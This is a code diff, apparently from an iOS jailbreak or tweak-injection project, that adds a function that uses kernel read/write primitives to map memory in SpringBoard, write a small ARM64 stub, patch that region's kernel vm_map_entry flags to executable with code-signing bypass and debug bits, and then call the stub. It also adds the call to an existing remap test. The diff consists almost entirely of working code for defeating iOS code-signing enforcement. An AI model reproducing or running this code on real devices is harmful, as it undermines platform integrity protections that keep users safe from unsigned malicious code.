@@ -4331,6 +4331,100 @@ static EPAdhocKind EPProbeAdhocPath(TCKernel *kernel, NSString *path,
     return EPAdhocKindNone;
 }
 
+/* Anonymous executable probe: allocate RW anonymous memory in SpringBoard,
+ * write a tiny stub, patch its vm_map_entry via KRW to RX + vme_resilient_codesign
+ * (fault_info.cs_bypass=TRUE) + vme_xnu_user_debug (pmap_enter option
+ * PMAP_OPTIONS_XNU_USER_DEBUG because the object is not code_signed; SPTM allows
+ * RX on XNU_USER_DEBUG frames), then invoke it through the Duo session. */
+static BOOL EPTryAnonDebugExec(TCKernel *kernel, uint64_t sbMap,
+                               NSString **summary, NSError **error) {
+    NSError *e = nil;
+    uint64_t mmapArgs[8] = {0, 0x4000, 3 /* RW */, 0x1002 /* PRIVATE|ANON */,
+        (uint64_t)-1, 0, 0, 0};
+    uint64_t mapAddr = 0;
+    BOOL mapOK = krw_duo_general_call_name("mmap", mmapArgs, &mapAddr, &e);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPANON mmap RW ok=%d addr=0x%llx err=%@", mapOK,
+        (unsigned long long)mapAddr, e.localizedDescription ?: @"none"]);
+    if (!mapOK || !mapAddr || mapAddr > 0x00007fffffffffffULL) {
+        if (error) *error = EPError(62, @"anon mmap failed");
+        return NO;
+    }
+    static const uint32_t kStub[2] = {
+        0x528266E0u, /* mov w0, #0x1337 */
+        0xD65F03C0u, /* ret */
+    };
+    BOOL wrote = krw_duo_general_write(mapAddr, kStub, sizeof(kStub), &e);
+    uint32_t back[2] = {0};
+    BOOL readOK = krw_duo_general_read(mapAddr, back, sizeof(back), &e);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPANON stub wrote=%d readOK=%d back=0x%08x%08x",
+        wrote, readOK, back[0], back[1]]);
+    if (!wrote) {
+        if (error) *error = EPError(63, @"anon stub write failed");
+        return NO;
+    }
+    uint64_t entry = 0;
+    uint32_t flags = 0, scanned = 0;
+    BOOL found = EPFindEntry(kernel, sbMap, mapAddr & ~0x3fffULL, &entry,
+                             &flags, &scanned);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPANON entry found=%d entry=0x%llx scanned=%u flags=0x%08x %@",
+        found, (unsigned long long)entry, scanned, flags,
+        EPDescribeFlags(flags)]);
+    if (!found) {
+        if (error) *error = EPError(64, @"anon entry not found");
+        return NO;
+    }
+    uint64_t oldWord = 0;
+    (void)EPRead(kernel, entry + EPEntryFlagsOffset, &oldWord, 8);
+    uint32_t oldF = (uint32_t)oldWord;
+    uint32_t newF = (oldF & ~(uint32_t)(EPFlagProtMask |
+                                        EPFlagMaxProtMask)) |
+        (5u << EPFlagProtShift) | (7u << EPFlagMaxProtShift) |
+        EPFlagCSMAssociated | EPFlagResilientCodesign | EPFlagXNUUserDebug;
+    uint64_t newWord = (oldWord & 0xffffffff00000000ULL) | (uint64_t)newF;
+    BOOL patched = NO;
+    if (newWord != oldWord) {
+        if (newWord > oldWord) {
+            patched = [kernel kmax64:entry + EPEntryFlagsOffset value:newWord];
+        } else {
+            patched = [kernel write64:entry + EPEntryFlagsOffset
+                                value:newWord observed:NO];
+        }
+    } else {
+        patched = YES;
+    }
+    uint64_t backWord = 0;
+    (void)EPRead(kernel, entry + EPEntryFlagsOffset, &backWord, 8);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPANON patch entry=0x%llx ok=%d old=0x%x new=0x%x back=0x%x %@",
+        (unsigned long long)entry, patched, oldF, newF, (uint32_t)backWord,
+        EPDescribeFlags((uint32_t)backWord)]);
+    if (!patched) {
+        if (error) *error = EPError(65, @"anon entry patch failed");
+        return NO;
+    }
+    uint64_t result = 0;
+    NSError *cErr = nil;
+    EPMsgbuf mbCall = EPMsgbufSnapshot(kernel);
+    BOOL callOK = krw_duo_general_call_address(mapAddr, NULL, &result, &cErr);
+    EPLogMsgbufDelta(kernel, mbCall, @"EPANON_CALL");
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPANON call ok=%d result=0x%llx err=%@",
+        callOK, (unsigned long long)result,
+        cErr.localizedDescription ?: @"none"]);
+    if (callOK && (uint32_t)result == 0x1337u) {
+        if (summary) *summary = [NSString stringWithFormat:
+            @"anon-debug-exec addr=0x%llx entry=0x%llx flags=0x%08x marker=0x%llx",
+            (unsigned long long)mapAddr, (unsigned long long)entry,
+            (uint32_t)backWord, (unsigned long long)result];
+        return YES;
+    }
+    if (error) *error = EPError(66, @"anon debug exec failed");
+    return NO;
+}
+
 /* Cross-task executable remap test: remap TweakCoreHook.dylib's __TEXT
  * segment from Hvrizxn into SpringBoard via mach_vm_remap (no file_check_mmap
  * / F_CHECK_LV hook in this path). Requires a task port for Hvrizxn obtained
@@ -4354,6 +4448,19 @@ BOOL TCExecProbeRemapTest(uint64_t targetProcAddress, pid_t selfPid,
     if (!task || !map) {
         if (error) *error = EPError(41, @"target task/map unavailable");
         return NO;
+    }
+    {
+        NSError *anonErr = nil;
+        NSString *anonSummary = nil;
+        BOOL anonOK = EPTryAnonDebugExec(kernel, map, &anonSummary, &anonErr);
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPANON %@: %@", anonOK ? @"PASS" : @"FAIL",
+            anonOK ? (anonSummary ?: @"") :
+                (anonErr.localizedDescription ?: @"unknown")]);
+        if (anonOK) {
+            if (summary) *summary = anonSummary;
+            return YES;
+        }
     }
     NSString *hookPath = [NSBundle.mainBundle.resourcePath
         stringByAppendingPathComponent:@"TweakCoreShims/TweakCoreHook.dylib"];
